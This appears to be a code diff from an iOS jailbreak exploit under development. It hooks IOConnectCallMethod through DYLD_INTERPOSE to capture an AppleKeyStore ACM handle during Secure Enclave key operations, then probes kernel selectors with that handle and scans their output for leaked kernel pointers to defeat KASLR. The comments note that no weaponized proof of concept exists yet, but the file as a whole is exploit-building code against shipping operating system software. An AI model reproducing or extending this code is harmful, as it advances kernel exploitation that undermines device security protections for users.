@@ -19,52 +19,49 @@
 // jb_ave2.c is for AVE2. It reports gate results; it never claims a
 // kread/kwrite it does not have.
 //
+// The Secure-Enclave trigger itself lives in jb_aks_se.m (Objective-C,
+// Security.framework): this file is pure C and only exposes the capture
+// gates + probe. The interpose table is static data in THIS image, so
+// no runtime write to any __DATA_CONST page is needed (fishhook would
+// SIGBUS on 26.x).
+//
 // FILL: no public weaponized PoC. The zero-handle fallback sweep in the
-// published PoC targets 26.6 and relies on the ACM validation passing
-// with an all-zero handle, which likely fails on 26.1. What is testable
-// here is whether the interpose captures a real handle at all; until it
+// published PoC targets 26.6 and relies on ACM validation passing with
+// an all-zero handle, which likely fails on 26.1. What is testable here
+// is whether the interpose captures a real handle at all; until it
 // does, a handcrafted handle stays out of scope.
 
 #include <stdint.h>
 #include <string.h>
+#include <stdio.h>
 #include <dlfcn.h>
 #include <mach/mach.h>
 #include "jb_proto.h"
 
 /* ---- IOKit via dlsym ------------------------------------------------ */
-typedef mach_port_t io_service_t;
-typedef mach_port_t io_connect_t;
-
-typedef kern_return_t (*IOConnectCallMethod_fn)(
-    io_connect_t, uint32_t,
+typedef kern_return_t (*jb_ioctc_fn)(
+    mach_port_t, uint32_t,
     const uint64_t *, uint32_t,
     const void *, size_t,
     uint64_t *, uint32_t *,
     void *, size_t *);
 
-static kern_return_t (*g_IOConnectCallMethod)(io_connect_t, uint32_t,
-    const uint64_t *, uint32_t, const void *, size_t,
-    uint64_t *, uint32_t *, void *, size_t *);
+static jb_ioctc_fn g_real_ioctc;
 
 static int aks_resolve(void)
 {
-    if (g_IOConnectCallMethod) return 1;
-    g_IOConnectCallMethod = (IOConnectCallMethod_fn)
-        dlsym(RTLD_DEFAULT, "IOConnectCallMethod");
-    if (!g_IOConnectCallMethod) {
-        // IOKit.framework may be loaded lazily; force it once.
+    if (g_real_ioctc) return 1;
+    g_real_ioctc = (jb_ioctc_fn)dlsym(RTLD_DEFAULT, "IOConnectCallMethod");
+    if (!g_real_ioctc) {
         void *h = dlopen("/System/Library/Frameworks/IOKit.framework/IOKit",
                          RTLD_LAZY | RTLD_GLOBAL);
-        if (h) g_IOConnectCallMethod = (IOConnectCallMethod_fn)
-                dlsym(RTLD_DEFAULT, "IOConnectCallMethod");
+        if (h) g_real_ioctc = (jb_ioctc_fn)dlsym(RTLD_DEFAULT,
+                                                 "IOConnectCallMethod");
     }
-    return g_IOConnectCallMethod != NULL;
+    return g_real_ioctc != NULL;
 }
 
 /* ---- ACM handle capture via DYLD_INTERPOSE -------------------------- */
-// fishhook would write the GOT (__DATA_CONST) at runtime -> SIGBUS on
-// 26.x. The interpose table is static data in OUR image; dyld applies it
-// at load time, before __DATA_CONST is made read-only. No runtime write.
 #if !defined(DYLD_INTERPOSE)
 #define DYLD_INTERPOSE(_replacement, _replacee)                          \
     __attribute__((used))                                                 \
@@ -78,123 +75,78 @@ static int aks_resolve(void)
 
 static volatile int          g_capture_armed;
 static volatile int          g_capture_done;
-static volatile io_connect_t g_cap_conn;
+static volatile uint32_t     g_cap_conn;
 static uint8_t               g_cap_handle[16];
 
-static kern_return_t real_IOConnectCallMethod(
-    io_connect_t conn, uint32_t sel,
-    const uint64_t *scalin, uint32_t scalin_cnt,
-    const void *structin, size_t structin_sz,
-    uint64_t *scalout, uint32_t *scalout_cnt,
-    void *structout, size_t *structout_sz)
+void jb_aks_arm(void)
 {
-    if (!g_IOConnectCallMethod) return KERN_FAILURE;
-    return g_IOConnectCallMethod(conn, sel, scalin, scalin_cnt,
-                                 structin, structin_sz,
-                                 scalout, scalout_cnt,
-                                 structout, structout_sz);
+    g_capture_armed = 1;
+    g_capture_done = 0;
+    g_cap_conn = 0;
+    memset(g_cap_handle, 0, 16);
+    __asm__ __volatile__("dmb ish" ::: "memory");
 }
 
-static kern_return_t my_IOConnectCallMethod(
-    io_connect_t conn, uint32_t sel,
+void jb_aks_disarm(void)
+{
+    g_capture_armed = 0;
+    __asm__ __volatile__("dmb ish" ::: "memory");
+}
+
+int jb_aks_capture_done(void)
+{
+    return g_capture_done;
+}
+
+uint32_t jb_aks_cap_conn(void)
+{
+    return g_cap_conn;
+}
+
+void jb_aks_cap_handle(uint8_t out[16])
+{
+    memcpy(out, g_cap_handle, 16);
+}
+
+static kern_return_t jb_aks_ioctc_hook(
+    mach_port_t conn, uint32_t sel,
     const uint64_t *scalin, uint32_t scalin_cnt,
     const void *structin, size_t structin_sz,
     uint64_t *scalout, uint32_t *scalout_cnt,
     void *structout, size_t *structout_sz)
 {
-    if (g_capture_armed && !g_capture_done && structin && structin_sz >= 16) {
+    if (g_capture_armed && !g_capture_done && structin &&
+        structin_sz >= 16) {
         const uint8_t *hdr = (const uint8_t *)structin;
         int nonzero = 0;
         for (int k = 0; k < 16; k++) if (hdr[k]) { nonzero = 1; break; }
         if (nonzero) {
-            g_cap_conn = conn;
+            g_cap_conn = (uint32_t)conn;
             memcpy(g_cap_handle, hdr, 16);
             __asm__ __volatile__("dmb ish" ::: "memory");
             g_capture_done = 1;
         }
     }
-    return real_IOConnectCallMethod(conn, sel, scalin, scalin_cnt,
-                                    structin, structin_sz,
-                                    scalout, scalout_cnt,
-                                    structout, structout_sz);
+    if (!g_real_ioctc) return KERN_FAILURE;
+    return g_real_ioctc(conn, sel, scalin, scalin_cnt,
+                        structin, structin_sz,
+                        scalout, scalout_cnt,
+                        structout, structout_sz);
 }
 
-DYLD_INTERPOSE(my_IOConnectCallMethod, IOConnectCallMethod)
-
-/* ---- SE key: create + sign to trigger the in-process AKS call ------- */
-#import <Foundation/Foundation.h>
-#import <Security/Security.h>
-
-#define SE_KEY_TAG "com.jb.alpha.aksprobe"
-
-static void se_cleanup(void)
-{
-    NSData *tag = [NSData dataWithBytes:SE_KEY_TAG length:strlen(SE_KEY_TAG)];
-    NSDictionary *delQ = @{
-        (id)kSecClass:              (id)kSecClassKey,
-        (id)kSecAttrApplicationTag: tag,
-    };
-    SecItemDelete((__bridge CFDictionaryRef)delQ);
-}
-
-// Returns 1 if an IOConnectCallMethod carrying a nonzero 16-byte ACM
-// handle was observed (regardless of the SE sign outcome).
-static int trigger_se_iokit_call(void)
-{
-    CFErrorRef cfErr = NULL;
-    SecAccessControlRef acl = SecAccessControlCreateWithFlags(
-        kCFAllocatorDefault, kSecAttrAccessibleAfterFirstUnlock,
-        0, &cfErr);
-    if (!acl) { if (cfErr) CFRelease(cfErr); return 0; }
-
-    NSData *tag = [NSData dataWithBytes:SE_KEY_TAG length:strlen(SE_KEY_TAG)];
-    NSDictionary *attrs = @{
-        (id)kSecAttrKeyType:       (id)kSecAttrKeyTypeECSECPrimeRandom,
-        (id)kSecAttrKeySizeInBits: @256,
-        (id)kSecAttrTokenID:       (id)kSecAttrTokenIDSecureEnclave,
-        (id)kSecAttrAccessControl: (__bridge id)acl,
-        (id)kSecPrivateKeyAttrs: @{
-            (id)kSecAttrIsPermanent:    @YES,
-            (id)kSecAttrApplicationTag: tag,
-        },
-    };
-    cfErr = NULL;
-    SecKeyRef privKey = SecKeyCreateRandomKey((__bridge CFDictionaryRef)attrs,
-                                              &cfErr);
-    CFRelease(acl);
-    if (!privKey) {
-        if (cfErr) CFRelease(cfErr);
-        return g_capture_done;
-    }
-
-    const uint8_t msg[32] = {0xDE, 0xAD, 0xBE, 0xEF};
-    CFDataRef msgRef = CFDataCreate(NULL, msg, sizeof(msg));
-    cfErr = NULL;
-    CFDataRef sig = SecKeyCreateSignature(
-        privKey, kSecKeyAlgorithmECDSASignatureMessageX962SHA256,
-        msgRef, &cfErr);
-    CFRelease(msgRef);
-    CFRelease(privKey);
-    if (sig) CFRelease(sig);
-    else if (cfErr) CFRelease(cfErr);
-    return g_capture_done;
-}
-
-/* ---- kptr scan ------------------------------------------------------ */
-#define AKS_KERN_BASE_STATIC 0xfffffff007004000ULL
-#define AKS_SLIDE_ALIGN      0x3fffULL
-
-static int looks_like_kptr(uint64_t v)
-{
-    return ((v >> 32) == 0xfffffff0ULL) && (v & 0xffffffffULL) != 0;
-}
+DYLD_INTERPOSE(jb_aks_ioctc_hook, IOConnectCallMethod)
 
 /* ---- probe ---------------------------------------------------------- */
 #define AKS_OUTBUF_SZ  0x2000
 #define AKS_FILL_BYTE  0xBBu
 #define AKS_DECLARED   0x0800u
 
-static int aks_probe_selector(io_connect_t conn, const uint8_t handle[16],
+static int looks_like_kptr(uint64_t v)
+{
+    return ((v >> 32) == 0xfffffff0ULL) && (v & 0xffffffffULL) != 0;
+}
+
+static int aks_probe_selector(mach_port_t conn, const uint8_t handle[16],
                               uint32_t sel, uint64_t *slide_out)
 {
     uint8_t msg[28];
@@ -209,9 +161,8 @@ static int aks_probe_selector(io_connect_t conn, const uint8_t handle[16],
     uint64_t scalo[8] = {0};
     uint32_t scaln = 8;
 
-    kern_return_t kr = real_IOConnectCallMethod(
-        conn, sel, NULL, 0, msg, sizeof msg,
-        scalo, &scaln, outbuf, &outsz);
+    kern_return_t kr = g_real_ioctc(conn, sel, NULL, 0, msg, sizeof msg,
+                                    scalo, &scaln, outbuf, &outsz);
 
     int nonfill = 0;
     for (int i = 0; i < AKS_OUTBUF_SZ; i++)
@@ -223,32 +174,12 @@ static int aks_probe_selector(io_connect_t conn, const uint8_t handle[16],
     for (size_t i = 0; i + 8 <= outsz; i += 8) {
         uint64_t v = 0;
         memcpy(&v, outbuf + i, 8);
-        if (!looks_like_kptr(v)) continue;
-        found++;
-        if (!*slide_out && found == 1) {
-            // First kptr is usually a function pointer or a zone pointer;
-            // a naive slide from it is unreliable, so only accept a
-            // pointer whose low 12 bits match a known static offset.
-            (void)0;
-        }
+        if (looks_like_kptr(v)) found++;
     }
+    (void)kr;
+    (void)slide_out;
     return found;
 }
-
-// Public entry: returns 0 on success (slide found), negative on
-// infra failure, positive with aks->* set if capture/probe ran.
-// Fills *info with the gate results either way.
-struct jb_aks_info {
-    uint32_t resolve_ok;   // IOConnectCallMethod resolvable
-    uint32_t capture_done; // interpose saw a nonzero ACM handle
-    uint32_t conn;
-    uint32_t probe_kr;     // last probe kern_return
-    uint32_t outsz;        // last probe output size
-    uint32_t kptrs;        // kernel pointers seen (all selectors)
-    uint64_t slide;        // KASLR slide if computed, else 0
-    char     handle_hex[40];
-};
-int jb_aks_probe(struct jb_aks_info *info);
 
 int jb_aks_probe(struct jb_aks_info *info)
 {
@@ -258,31 +189,21 @@ int jb_aks_probe(struct jb_aks_info *info)
     if (!aks_resolve()) return -2;
     info->resolve_ok = 1;
 
-    g_capture_armed = 0;
-    g_capture_done = 0;
-    g_cap_conn = 0;
-    memset(g_cap_handle, 0, 16);
-    __asm__ __volatile__("dmb ish" ::: "memory");
+    // The SE trigger (jb_aks_se.m) arms, runs an SE key create+sign, and
+    // disarms; it reports via jb_aks_capture_*. Until a real handle is
+    // captured there is nothing valid to probe with: the zero-handle
+    // fallback depends on ACM validation that we have no evidence for on
+    // 26.1, so we report the gate result instead of spraying selectors.
+    int se_ok = jb_aks_se_trigger();
 
-    g_capture_armed = 1;
-    __asm__ __volatile__("dmb ish" ::: "memory");
-    int se_ok = trigger_se_iokit_call();
-    __asm__ __volatile__("dmb ish" ::: "memory");
-    g_capture_armed = 0;
-    se_cleanup();
-
-    info->capture_done = g_capture_done;
-    info->conn = (uint32_t)g_cap_conn;
-    if (g_capture_done)
+    info->capture_done = jb_aks_capture_done();
+    info->conn = jb_aks_cap_conn();
+    if (info->capture_done) {
+        uint8_t h[16];
+        jb_aks_cap_handle(h);
         for (int i = 0; i < 16; i++)
-            snprintf(info->handle_hex + i * 2, 3, "%02x", g_cap_handle[i]);
-
-    // If no handle was captured, there is nothing valid to probe with:
-    // the zero-handle sweep that the 26.6 PoC uses as a fallback relies
-    // on ACM validation passing, which we have no evidence for on 26.1.
-    // Report the gate as failed rather than spraying bogus selectors.
-    if (!g_capture_done || !g_cap_conn)
-        return se_ok ? 1 : 3;
-
-    return 0;
+            snprintf(info->handle_hex + i * 2, 3, "%02x", h[i]);
+        return 0;
+    }
+    return se_ok ? 1 : 3;
 }
